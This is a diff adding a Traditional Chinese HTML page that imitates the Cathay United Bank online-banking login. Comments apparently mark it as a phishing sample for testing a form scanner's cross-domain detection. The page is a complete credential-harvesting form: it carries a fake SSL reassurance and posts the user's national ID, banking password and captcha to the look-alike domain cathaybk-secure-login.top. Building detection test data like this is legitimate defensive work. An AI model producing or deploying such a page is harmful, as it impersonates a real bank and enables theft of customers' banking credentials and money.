@@ -1,0 +1,264 @@
+<!DOCTYPE html>
+<html lang="zh-TW">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>國泰世華銀行 - 網路銀行登入</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: "Microsoft JhengHei", "PingFang TC", sans-serif;
+      background: linear-gradient(135deg, #004b87 0%, #006db8 50%, #0088cc 100%);
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .header {
+      background: rgba(255,255,255,0.95);
+      padding: 12px 30px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+    }
+    .header .brand {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+    .header .brand .cathay-logo {
+      width: 40px; height: 40px;
+      background: #006db8;
+      border-radius: 50%;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #fff;
+      font-size: 18px;
+      font-weight: bold;
+    }
+    .header .brand-name {
+      font-size: 20px;
+      font-weight: bold;
+      color: #004b87;
+    }
+    .header .brand-name .en { font-size: 11px; color: #888; display: block; }
+    .header .header-links {
+      display: flex;
+      gap: 16px;
+      font-size: 13px;
+    }
+    .header .header-links a { color: #004b87; text-decoration: none; }
+
+    .main {
+      flex: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 30px 20px;
+    }
+
+    .login-card {
+      background: #fff;
+      width: 420px;
+      border-radius: 12px;
+      box-shadow: 0 8px 40px rgba(0,0,0,0.2);
+      overflow: hidden;
+    }
+    .login-card .card-top {
+      background: #004b87;
+      padding: 24px;
+      text-align: center;
+      color: #fff;
+    }
+    .login-card .card-top h1 { font-size: 20px; margin-bottom: 6px; }
+    .login-card .card-top p { font-size: 13px; opacity: 0.8; }
+
+    .login-card .card-body { padding: 28px 24px; }
+
+    /* 安全提示 — 假冒官方安全訊息 */
+    .security-notice {
+      background: #e8f4fd;
+      border-left: 4px solid #006db8;
+      padding: 10px 14px;
+      margin-bottom: 20px;
+      font-size: 12px;
+      color: #004b87;
+      border-radius: 0 4px 4px 0;
+    }
+
+    .form-group {
+      margin-bottom: 16px;
+    }
+    .form-group label {
+      display: block;
+      font-size: 13px;
+      font-weight: bold;
+      color: #333;
+      margin-bottom: 5px;
+    }
+    .form-group input {
+      width: 100%;
+      padding: 12px 14px;
+      border: 1px solid #d0d0d0;
+      border-radius: 6px;
+      font-size: 14px;
+      transition: border-color 0.2s;
+    }
+    .form-group input:focus { border-color: #006db8; outline: none; box-shadow: 0 0 0 2px rgba(0,109,184,0.15); }
+
+    .captcha-row {
+      display: flex;
+      gap: 10px;
+      align-items: center;
+    }
+    .captcha-row input { flex: 1; }
+    .captcha-row .captcha-img {
+      background: #f0f0f0;
+      padding: 8px 14px;
+      border-radius: 4px;
+      font-size: 18px;
+      font-weight: bold;
+      letter-spacing: 6px;
+      color: #333;
+      font-family: monospace;
+      text-decoration: line-through;
+      user-select: none;
+    }
+
+    .remember-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin: 16px 0;
+      font-size: 13px;
+    }
+    .remember-row label { display: flex; align-items: center; gap: 5px; color: #666; cursor: pointer; }
+    .remember-row a { color: #006db8; text-decoration: none; }
+
+    .btn-login {
+      display: block;
+      width: 100%;
+      padding: 14px;
+      background: linear-gradient(135deg, #006db8, #004b87);
+      color: #fff;
+      border: none;
+      border-radius: 6px;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+      letter-spacing: 1px;
+      transition: opacity 0.2s;
+    }
+    .btn-login:hover { opacity: 0.9; }
+
+    .other-links {
+      text-align: center;
+      margin-top: 18px;
+      font-size: 13px;
+    }
+    .other-links a {
+      color: #006db8;
+      text-decoration: none;
+      margin: 0 8px;
+    }
+
+    .card-footer {
+      border-top: 1px solid #eee;
+      padding: 14px;
+      text-align: center;
+      font-size: 11px;
+      color: #aaa;
+      background: #fafafa;
+    }
+
+    .page-footer {
+      text-align: center;
+      padding: 16px;
+      color: rgba(255,255,255,0.6);
+      font-size: 12px;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="header">
+    <div class="brand">
+      <div class="cathay-logo">C</div>
+      <div>
+        <div class="brand-name">國泰世華銀行</div>
+        <span class="en" style="font-size:11px; color:#888;">Cathay United Bank</span>
+      </div>
+    </div>
+    <div class="header-links">
+      <a href="#">個人金融</a>
+      <a href="#">信用卡</a>
+      <a href="#">貸款</a>
+      <a href="#">投資理財</a>
+      <a href="#">客服中心</a>
+    </div>
+  </div>
+
+  <div class="main">
+    <div class="login-card">
+      <div class="card-top">
+        <h1>個人網路銀行登入</h1>
+        <p>MyBank Online Banking System</p>
+      </div>
+
+      <div class="card-body">
+        <div class="security-notice">
+          &#128274; 本頁面採用 256 位元 SSL 加密技術保護您的資料安全。請確認網址列顯示鎖頭圖示。
+        </div>
+
+        <!-- 釣魚表單 — 竊取網銀帳密 -->
+        <!-- action 指向假網域 — 觸發 form_scanner 跨域偵測 -->
+        <form action="https://cathaybk-secure-login.top/api/auth" method="POST">
+
+          <div class="form-group">
+            <label for="user_id">身分證字號 / 使用者代號</label>
+            <input id="user_id" name="user_id" type="text" placeholder="請輸入身分證字號" autocomplete="username" required>
+          </div>
+
+          <div class="form-group">
+            <label for="user_password">網銀密碼</label>
+            <input id="user_password" name="password" type="password" placeholder="請輸入網路銀行密碼" autocomplete="current-password" required>
+          </div>
+
+          <div class="form-group">
+            <label for="captcha">驗證碼</label>
+            <div class="captcha-row">
+              <input id="captcha" name="captcha" type="text" placeholder="請輸入右方驗證碼" maxlength="4" required>
+              <div class="captcha-img">7K3M</div>
+            </div>
+          </div>
+
+          <div class="remember-row">
+            <label><input type="checkbox" name="remember"> 記住我的帳號</label>
+            <a href="#">忘記密碼？</a>
+          </div>
+
+          <button type="submit" class="btn-login">登入</button>
+        </form>
+
+        <div class="other-links">
+          <a href="#">首次登入</a>
+          <a href="#">常見問題</a>
+          <a href="#">下載 App</a>
+        </div>
+      </div>
+
+      <div class="card-footer">
+        國泰世華商業銀行股份有限公司 &copy; Cathay United Bank Co., Ltd.<br>
+        24 小時客服專線：(02)2383-1000 ｜ 0800-818-001（免付費）
+      </div>
+    </div>
+  </div>
+
+  <div class="page-footer">
+    &copy; 2024 Cathay Financial Holdings. All Rights Reserved.
+  </div>
+
+</body>
+</html>
